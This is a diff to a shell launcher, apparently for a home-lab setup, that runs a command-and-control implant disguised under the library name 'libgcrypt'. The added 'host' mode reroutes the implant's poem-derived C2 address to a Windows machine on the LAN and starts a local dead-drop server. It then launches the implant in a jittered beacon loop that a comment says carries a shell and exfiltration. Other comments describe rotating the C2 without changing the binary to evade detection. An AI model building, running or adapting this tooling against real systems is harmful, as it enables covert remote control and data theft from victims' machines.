@@ -16,6 +16,9 @@
 #   resolve       print the resolved C2 and exit
 #   rotate W      change one word in the poem (W = a dictionary word); the C2
 #                 moves and the binary stays byte-for-byte the same
+#   host IP       point the resolved C2 at a real host over the bridged LAN
+#                 (IP = the Windows box running c2_host.py, e.g. 192.168.1.6)
+#                 instead of aliasing it onto lo
 set -euo pipefail
 cd "$(dirname "$0")"
 
@@ -118,6 +121,26 @@ PY
     exec env SUPPORT_URL="$SUPPORT" ./libgcrypt --loop --interval "${INTERVAL:-5}" --jitter 1
     ;;
 
+  host)
+    hostip="${2:-}"
+    [ -n "$hostip" ] || { echo "usage: $0 host <windows-host-ip>   e.g. ./run-in-kali.sh host 192.168.1.6"; exit 2; }
+    addr="$(resolve_c2)"
+    # make sure a previous lo alias does not hijack the address
+    if [ "$(id -u)" = 0 ]; then ip addr del "$addr/32" dev lo 2>/dev/null || true
+    else sudo ip addr del "$addr/32" dev lo 2>/dev/null || true; fi
+    say "pointing C2 $addr at the host $hostip over the bridge"
+    if [ "$(id -u)" = 0 ]; then
+      ip route replace "$addr/32" via "$hostip"
+    else
+      sudo ip route replace "$addr/32" via "$hostip"
+    fi
+    python3 dropbox_server.py & DPB=$!     # keep the dead drop local; only the beacon/shell/exfil go to the host
+    trap 'kill $DPB 2>/dev/null || true' EXIT
+    sleep 1
+    say "running implant against the host C2 (Ctrl-C to stop)"
+    SUPPORT_URL="$SUPPORT" ./libgcrypt --loop --interval "${INTERVAL:-5}" --jitter 1
+    ;;
+
   stop)
     for n in watchdog c2 dropbox; do
       f="$RUN_DIR/$n.pid"
@@ -136,5 +159,5 @@ PY
     ;;
 
   *)
-    echo "usage: $0 {fg|bg|supervise|stop|status|resolve|rotate}"; exit 2;;
+    echo "usage: $0 {fg|bg|supervise|host <ip>|stop|status|resolve|rotate}"; exit 2;;
 esac
